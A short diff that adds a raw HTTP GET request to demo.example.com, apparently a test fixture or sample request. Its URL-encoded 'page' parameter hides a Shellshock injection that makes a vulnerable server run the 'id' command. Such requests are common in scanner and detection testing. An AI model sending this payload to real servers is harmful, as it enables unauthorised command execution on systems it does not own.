@@ -1,0 +1,4 @@
+GET /a?page=%28%29%20%7B%20%3A%3B%7D%3B%20%65%63%68%6F%3B%20%69%64 HTTP/1.1
+Host: demo.example.com
+Connection: close
+
